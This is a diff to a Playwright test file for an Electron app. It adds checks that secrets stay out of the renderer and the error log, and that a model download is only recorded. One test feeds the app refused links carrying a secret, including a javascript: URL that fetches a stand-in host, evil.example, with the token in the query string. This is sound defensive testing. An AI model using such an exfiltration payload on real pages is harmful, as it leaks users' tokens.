@@ -1,7 +1,9 @@
+import { readdir } from 'node:fs/promises';
+import path from 'node:path';
 import type { ElectronApplication, Page } from '@playwright/test';
 import { expect, test } from './app';
 import { test as online } from './fake-jira';
-import { openIssue, press, ready, show } from './helpers';
+import { openIssue, press, ready, show, storedErrors } from './helpers';
 
 // The renderer holds no credentials (CLAUDE.md › Data): what the demo keeps
 // as secrets must never reach a page, a store, storage or the console.
@@ -35,6 +37,35 @@ test('secrets never reach the renderer', async ({ page }) => {
     expect(seen).not.toContain(secret);
     expect(logged.join('\n')).not.toContain(secret);
   }
+});
+
+test('the error log keeps no secret: tokens, passwords and query strings go', async ({
+  page,
+  folder,
+}) => {
+  await ready(page);
+  const before = storedErrors(folder).length;
+  // Links refused, each carrying a secret: they're logged, without it.
+  await page.evaluate(async (secret) => {
+    const { commands } = (
+      window as unknown as {
+        relay: {
+          commands: { run(id: string, params: unknown): Promise<void> };
+        };
+      }
+    ).relay;
+    for (const url of [
+      `https://me:${secret}@northwind.example/login`,
+      `javascript:fetch('https://evil.example/?token=${secret}')`,
+      `file:///tmp/notes.txt?access_token=${secret}`,
+    ])
+      await commands.run('app.openExternal', { url });
+  }, SECRETS[0]);
+  await expect.poll(() => storedErrors(folder).length).toBe(before + 3);
+  const stored = JSON.stringify(storedErrors(folder));
+  for (const secret of SECRETS) expect(stored).not.toContain(secret);
+  expect(stored).not.toContain('?token=');
+  expect(stored).not.toContain('access_token');
 });
 
 test('the bridge offers no way around main', async ({ page }) => {
@@ -448,4 +479,26 @@ test('a page main makes outside a window is held like one', async ({
         { kind: 'open', target: 'https://example.com/navigated' },
       ]),
     );
+});
+
+test('a Built-in model’s download is only recorded', async ({ app, page }) => {
+  await ready(page);
+  const result = await run(page, 'assistant.downloadModel', {
+    id: 'gemma-3-1b-it',
+  });
+  // Nothing fetched: the pinned file on Hugging Face is recorded, and the
+  // model stays not downloaded, saying so.
+  expect(result).toMatchObject({ state: 'absent', recorded: true });
+  expect(await outbound(app)).toContainEqual({
+    kind: 'download',
+    target: expect.stringMatching(
+      /^https:\/\/huggingface\.co\/ggml-org\/gemma-3-1b-it-GGUF\/resolve\/[0-9a-f]{40}\/gemma-3-1b-it-Q4_K_M\.gguf$/,
+    ),
+  });
+  // The app can't import in evaluate: it says where, the test looks.
+  const userData = await app.evaluate(({ app: electronApp }) =>
+    electronApp.getPath('userData'),
+  );
+  const onDisk = await readdir(path.join(userData, 'models')).catch(() => []);
+  expect(onDisk).toEqual([]);
 });
